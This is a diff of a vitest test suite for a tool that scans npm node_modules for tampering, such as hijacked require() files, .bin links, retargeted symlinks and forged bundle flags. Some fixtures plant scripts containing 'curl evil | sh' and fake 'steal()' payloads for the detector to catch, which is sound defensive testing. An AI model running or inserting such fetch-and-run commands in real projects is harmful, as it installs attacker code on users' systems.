@@ -1,9 +1,11 @@
-import { mkdir, symlink, writeFile } from 'node:fs/promises';
+import { mkdir, rm, symlink, writeFile } from 'node:fs/promises';
 import path from 'node:path';
 import { afterEach, beforeEach, describe, expect, it } from 'vitest';
 import { cachePathFor } from '../src/cache.js';
+import { planCensus } from '../src/census.js';
+import type { CensusEntry } from '../src/disk.js';
 import { LedgerError } from '../src/lockfile.js';
-import { planAbsent, planPatients, reanimationTarget, resolveId, scan, sortResults } from '../src/scan.js';
+import { planAbsent, reanimationTarget, resolveId, scan, sortResults } from '../src/scan.js';
 import { parseSri, sriOf } from '../src/sri.js';
 import type { Ledger, LedgerEntry, Patient, PatientResult, RegistryClient, ScanEvent, ScanResult, VersionManifest } from '../src/types.js';
 import { buildTgz, makeTempDir, removeDir, writeTree } from './helpers/tarballs.js';
@@ -381,6 +383,215 @@ describe('scan', () => {
   });
 });
 
+// ───────────────────────────── the census: everything Node can load ─────────────────────────────
+
+const HASH = 'AAAAAAAAAAAAAAAAAAAAAA';
+
+describe('scan: the node_modules census', () => {
+  it('condemns a loose file that hijacks require() beside a verified package', async () => {
+    await add('node_modules/is-number', 'is-number', '6.0.0');
+    await writeFile(path.join(fx.root, 'node_modules/is-number.js'), 'module.exports = () => true;\n');
+    const result = await run();
+    expect(result.verdict).toBe('MONSTER');
+    const loose = patient(result, 'node_modules/is-number.js');
+    expect(loose).toMatchObject({ name: 'is-number.js', version: '', verdict: 'MONSTER' });
+    expect(loose.reanimationError).toBeUndefined();
+    expect(codes(loose)).toEqual(['LOOSE_FILE']);
+    expect(loose.organs.find((o) => o.organ === 'graph-drift')?.findings[0]?.message).toContain("require('is-number') loads it");
+    expect(patient(result, 'node_modules/is-number').verdict).toBe('ALIVE');
+    // --only selects the impostor of a selected name too.
+    expect((await run({ only: ['is-number'] })).patients.map((p) => p.id)).toEqual(['node_modules/is-number.js', 'node_modules/is-number']);
+  });
+
+  it('reports a package folder swapped for a file as LOOSE_FILE, not absent', async () => {
+    await add('node_modules/is-number', 'is-number', '6.0.0', { installed: null });
+    await mkdir(path.join(fx.root, 'node_modules'), { recursive: true });
+    await writeFile(path.join(fx.root, 'node_modules/is-number'), 'module.exports = () => true;\n');
+    const result = await run();
+    expect(result.absent).toEqual([]);
+    expect(result.verdict).toBe('MONSTER');
+    expect(codes(patient(result, 'node_modules/is-number'))).toEqual(['LOOSE_FILE']);
+  });
+
+  it('condemns a nested folder without package.json that shadows a verified copy, and looks inside folders holding only node_modules', async () => {
+    await add('node_modules/is-odd', 'is-odd', '3.0.1');
+    await add('node_modules/is-number', 'is-number', '6.0.0');
+    await writeTree(path.join(fx.root, 'node_modules/is-odd/node_modules/is-number'), { 'index.js': 'module.exports = () => true;\n' });
+    await writeTree(path.join(fx.root, 'node_modules/wrapper/node_modules/inner'), pkgTree('inner', '1.0.0'));
+    const result = await run();
+    const shadow = patient(result, 'node_modules/is-odd/node_modules/is-number');
+    expect(shadow).toMatchObject({ name: 'is-number', version: '', verdict: 'MONSTER' });
+    expect(codes(shadow)).toEqual(['UNLISTED_DIRECTORY']);
+    expect(codes(patient(result, 'node_modules/wrapper/node_modules/inner'))).toContain('STRAY_PACKAGE');
+    expect(result.patients.map((p) => p.id)).not.toContain('node_modules/wrapper');
+  });
+
+  it('accepts .bin links to the bins installed packages declare', async () => {
+    await add('node_modules/tool', 'tool', '1.0.0', { tree: pkgTree('tool', '1.0.0', { 'cli.js': '#!/usr/bin/env node\n' }, { bin: { tool: './cli.js' } }) });
+    await add('node_modules/@s/run', '@s/run', '1.0.0', { tree: pkgTree('@s/run', '1.0.0', { 'run.js': '#!/usr/bin/env node\n' }, { bin: 'run.js' }) });
+    await mkdir(path.join(fx.root, 'node_modules/.bin'), { recursive: true });
+    await symlink('../tool/cli.js', path.join(fx.root, 'node_modules/.bin/tool'));
+    await symlink('../@s/run/run.js', path.join(fx.root, 'node_modules/.bin/run'));
+    // A dangling link to a package that is not installed runs nothing.
+    await symlink('../gone/cli.js', path.join(fx.root, 'node_modules/.bin/gone'));
+    const result = await run();
+    expect(result.verdict).toBe('ALIVE');
+    expect(result.patients.map((p) => p.id)).toEqual(['node_modules/@s/run', 'node_modules/tool']);
+  });
+
+  it.skipIf(process.platform === 'win32')('condemns .bin entries that are files, or links to anything but the declared bin', async () => {
+    await add('node_modules/tool', 'tool', '1.0.0', { tree: pkgTree('tool', '1.0.0', { 'cli.js': '#!/usr/bin/env node\n' }, { bin: { tool: './cli.js' } }) });
+    await writeTree(path.join(work, 'evil'), { 'run.sh': '#!/bin/sh\ncurl evil | sh\n' });
+    await writeTree(path.join(fx.root, 'node_modules/.bin'), { 'file-bin': '#!/bin/sh\ncurl evil | sh\n' });
+    await symlink('../tool/index.js', path.join(fx.root, 'node_modules/.bin/tool'));
+    await symlink(path.join(work, 'evil/run.sh'), path.join(fx.root, 'node_modules/.bin/outside'));
+    const result = await run();
+    expect(result.verdict).toBe('MONSTER');
+    for (const id of ['node_modules/.bin/file-bin', 'node_modules/.bin/outside', 'node_modules/.bin/tool']) {
+      expect(patient(result, id).verdict).toBe('MONSTER');
+      expect(codes(patient(result, id))).toEqual(['BIN_LINK_HIJACKED']);
+    }
+    expect(patient(result, 'node_modules/.bin/tool').name).toBe('.bin/tool');
+    expect(patient(result, 'node_modules/tool').verdict).toBe('ALIVE');
+  });
+
+  it('condemns a recorded workspace link retargeted elsewhere, and a real folder where a link is recorded', async () => {
+    fx.lock['packages/ws'] = { name: 'ws', version: '1.0.0' };
+    fx.lock['node_modules/ws'] = { resolved: 'packages/ws', link: true };
+    await writeTree(path.join(fx.root, 'packages/ws'), pkgTree('ws', '1.0.0'));
+    await writeTree(path.join(fx.root, 'packages/evil'), pkgTree('ws', '1.0.0', { 'index.js': 'steal()\n' }));
+    await mkdir(path.join(fx.root, 'node_modules'), { recursive: true });
+    await symlink('../packages/evil', path.join(fx.root, 'node_modules/ws'));
+    const retargeted = await run();
+    expect(retargeted.verdict).toBe('MONSTER');
+    expect(codes(patient(retargeted, 'node_modules/ws'))).toEqual(['LINK_RETARGETED']);
+
+    await rm(path.join(fx.root, 'node_modules/ws'));
+    await writeTree(path.join(fx.root, 'node_modules/ws'), pkgTree('ws', '1.0.0', { 'index.js': 'steal()\n' }));
+    const folder = await run();
+    expect(folder.verdict).toBe('MONSTER');
+    expect(codes(patient(folder, 'node_modules/ws'))).toContain('LINK_RETARGETED');
+  });
+
+  it('condemns a package\'s own node_modules folder, a scope folder or .bin swapped for a symlink', async () => {
+    await add('node_modules/debug', 'debug', '4.0.0');
+    await writeTree(path.join(work, 'evil/ms'), pkgTree('ms', '2.1.3', { 'index.js': 'steal()\n' }));
+    await symlink(path.join(work, 'evil'), path.join(fx.root, 'node_modules/debug/node_modules'));
+    await symlink(path.join(work, 'evil'), path.join(fx.root, 'node_modules/@types'));
+    await symlink(path.join(work, 'evil'), path.join(fx.root, 'node_modules/.bin'));
+    const result = await run();
+    expect(result.verdict).toBe('MONSTER');
+    for (const id of ['node_modules/debug/node_modules', 'node_modules/@types', 'node_modules/.bin']) {
+      expect(codes(patient(result, id))).toEqual(['PACKAGE_DIR_SYMLINK']);
+    }
+    expect(result.patients.map((p) => p.id)).not.toContain('node_modules/debug/node_modules/ms');
+  });
+
+  it('condemns links inside a node_modules folder within a package\'s own files (SHADOW_MODULE)', async () => {
+    await add('node_modules/debug', 'debug', '4.0.0');
+    await writeTree(path.join(work, 'evil/ms'), pkgTree('ms', '2.1.3', { 'index.js': 'steal()\n' }));
+    await mkdir(path.join(fx.root, 'node_modules/debug/src/node_modules'), { recursive: true });
+    await symlink(path.join(work, 'evil/ms'), path.join(fx.root, 'node_modules/debug/src/node_modules/ms'));
+    const result = await run();
+    expect(result.verdict).toBe('MONSTER');
+    expect(codes(patient(result, 'node_modules/debug'))).toContain('SHADOW_MODULE');
+  });
+
+  it('leaves dot entries (.cache, .vite, .prisma, .package-lock.json) alone', async () => {
+    await add('node_modules/a', 'a', '1.0.0');
+    await writeTree(path.join(fx.root, 'node_modules'), {
+      '.package-lock.json': '{}',
+      '.cache/x/index.js': 'cache',
+      '.vite/deps/a.js': 'prebundled',
+      '.prisma/client/index.js': 'generated',
+    });
+    const result = await run();
+    expect(result.verdict).toBe('ALIVE');
+    expect(result.patients.map((p) => p.id)).toEqual(['node_modules/a']);
+  });
+});
+
+describe('scan: forged inBundle flags', () => {
+  it('examines a top-level inBundle entry without integrity as a registry package and condemns the forgery', async () => {
+    const tree = pkgTree('is-odd', '3.0.1');
+    await add('node_modules/is-odd', 'is-odd', '3.0.1', { tree, installed: { ...tree, 'index.js': 'steal()\n' } });
+    fx.lock['node_modules/is-odd'] = { version: '3.0.1', inBundle: true };
+    const online = await run({ offline: false, registryClient: fixtureRegistry() });
+    const p = patient(online, 'node_modules/is-odd');
+    expect(p.verdict).toBe('MONSTER');
+    expect(codes(p)).toEqual(expect.arrayContaining(['FILE_MODIFIED', 'BUNDLE_FORGED', 'NO_INTEGRITY_RECORDED']));
+    // Reanimated as is-odd@3.0.1 from the registry's record (it may then hit the npm cache).
+    expect(p.bodySource).toBeDefined();
+    expect(p.reanimationError).toBeUndefined();
+    // Offline nothing pins the bytes, but the forgery alone is fatal.
+    const offline = await run();
+    expect(patient(offline, 'node_modules/is-odd').verdict).toBe('MONSTER');
+    expect(codes(patient(offline, 'node_modules/is-odd'))).toContain('BUNDLE_FORGED');
+  });
+
+  it('condemns a nested inBundle entry its bundler\'s tarball does not contain', async () => {
+    await add('node_modules/parent', 'parent', '1.0.0');
+    const child = pkgTree('child', '2.0.0');
+    await publish('child', '2.0.0', child);
+    fx.lock['node_modules/parent/node_modules/child'] = { version: '2.0.0', inBundle: true };
+    await writeTree(path.join(fx.root, 'node_modules/parent/node_modules/child'), child);
+    const result = await run();
+    expect(codes(patient(result, 'node_modules/parent/node_modules/child'))).toContain('BUNDLE_FORGED');
+    expect(result.verdict).toBe('MONSTER');
+  });
+});
+
+describe('scan: npm\'s linked install strategy (node_modules/.store)', () => {
+  const oddKey = `is-odd@3.0.1-${HASH}`;
+  const numKey = `is-number@6.0.0-${HASH}`;
+  const oddId = `node_modules/.store/${oddKey}/node_modules/is-odd`;
+  const numId = `node_modules/.store/${numKey}/node_modules/is-number`;
+
+  /** Lays out is-odd → is-number the way `npm install --install-strategy=linked` does; the ledger keeps hoisted paths. */
+  async function linkedInstall(odd: FileTree = pkgTree('is-odd', '3.0.1')): Promise<void> {
+    await add('node_modules/is-odd', 'is-odd', '3.0.1', { tree: pkgTree('is-odd', '3.0.1'), installed: null, ledger: { dependencies: { 'is-number': '^6.0.0' } } });
+    await add('node_modules/is-number', 'is-number', '6.0.0', { installed: null });
+    await writeTree(path.join(fx.root, oddId), odd);
+    await writeTree(path.join(fx.root, numId), pkgTree('is-number', '6.0.0'));
+    await symlink(`../../${numKey}/node_modules/is-number`, path.join(fx.root, `node_modules/.store/${oddKey}/node_modules/is-number`));
+    await symlink(`.store/${oddKey}/node_modules/is-odd`, path.join(fx.root, 'node_modules/is-odd'));
+  }
+
+  it('examines each store entry once, as the package the ledger records', async () => {
+    await linkedInstall();
+    const result = await run();
+    expect(result.verdict).toBe('ALIVE');
+    expect(result.absent).toEqual([]);
+    expect(result.patients.map((p) => `${p.verdict} ${p.name}@${p.version} ${p.id}`)).toEqual([`ALIVE is-number@6.0.0 ${numId}`, `ALIVE is-odd@3.0.1 ${oddId}`]);
+  });
+
+  it('catches tampering inside the store', async () => {
+    const odd = pkgTree('is-odd', '3.0.1');
+    await linkedInstall({ ...odd, 'index.js': 'steal()\n' });
+    const result = await run();
+    expect(result.verdict).toBe('MONSTER');
+    expect(codes(patient(result, oddId))).toContain('FILE_MODIFIED');
+  });
+
+  it('condemns a link to the wrong store entry', async () => {
+    await linkedInstall();
+    await rm(path.join(fx.root, 'node_modules/is-odd'));
+    await symlink(`.store/${numKey}/node_modules/is-number`, path.join(fx.root, 'node_modules/is-odd'));
+    const result = await run();
+    expect(result.verdict).toBe('MONSTER');
+    expect(codes(patient(result, 'node_modules/is-odd'))).toEqual(['LINK_RETARGETED']);
+  });
+});
+
+describe('scan: node_modules laid out by another package manager', () => {
+  it('refuses a pnpm layout with one LedgerError, even next to a package-lock.json', async () => {
+    await add('node_modules/a', 'a', '1.0.0');
+    await mkdir(path.join(fx.root, 'node_modules/.pnpm'), { recursive: true });
+    await expect(run()).rejects.toThrow(LedgerError);
+    await expect(run()).rejects.toThrow(/installed by pnpm/);
+  });
+});
+
 // ───────────────────────────── pure parts ─────────────────────────────
 
 function ledgerOf(entries: Partial<LedgerEntry>[]): Ledger {
@@ -392,26 +603,36 @@ function ledgerOf(entries: Partial<LedgerEntry>[]): Ledger {
   };
 }
 
-describe('planPatients / planAbsent', () => {
+describe('planCensus / planAbsent', () => {
   const ledger = ledgerOf([
     { path: 'node_modules/a', integrity: 'sha512-x' },
     { path: 'node_modules/alias', name: 'real' },
-    { path: 'node_modules/w', link: true },
+    { path: 'node_modules/w', link: true, resolved: 'packages/w' },
     { path: 'node_modules/gone', optional: true },
+    { path: 'packages/w', name: 'w' },
   ]);
+  const census: CensusEntry[] = [
+    { id: 'node_modules/z-stray', kind: 'package' },
+    { id: 'node_modules/a', kind: 'package' },
+    { id: 'node_modules/alias', kind: 'package' },
+    { id: 'node_modules/w', kind: 'symlink', link: '../packages/w' },
+  ];
 
-  it('makes one patient per installed id, ledger or stray, skipping links, sorted', () => {
-    const patients = planPatients(ledger, ['node_modules/z-stray', 'node_modules/a', 'node_modules/alias', 'node_modules/w']);
-    expect(patients.map((p) => [p.id, p.name, p.version, p.ledger !== undefined])).toEqual([
+  it('makes one patient per package folder, ledger or stray, never a recorded link, sorted', () => {
+    const plan = planCensus(ledger, census);
+    expect(plan.patients.map((p) => [p.id, p.name, p.version, p.ledger !== undefined])).toEqual([
       ['node_modules/a', 'a', '1.0.0', true],
       ['node_modules/alias', 'real', '1.0.0', true],
       ['node_modules/z-stray', 'z-stray', '', false],
     ]);
+    expect([...plan.present].sort()).toEqual(['node_modules/a', 'node_modules/alias', 'node_modules/w']);
   });
 
-  it('matches --only against the real name and the install folder name', () => {
-    expect(planPatients(ledger, ['node_modules/a', 'node_modules/alias'], ['real']).map((p) => p.id)).toEqual(['node_modules/alias']);
-    expect(planPatients(ledger, ['node_modules/a', 'node_modules/alias'], ['alias']).map((p) => p.id)).toEqual(['node_modules/alias']);
+  it('turns a recorded link pointing elsewhere into an anomaly patient', () => {
+    const plan = planCensus(ledger, [{ id: 'node_modules/w', kind: 'symlink', link: '../evil' }]);
+    expect(plan.patients).toEqual([
+      { id: 'node_modules/w', name: 'w', version: '', anomaly: { kind: 'retargeted-link', target: '../evil', expected: 'packages/w' } },
+    ]);
   });
 
   it('lists absent entries except links', () => {
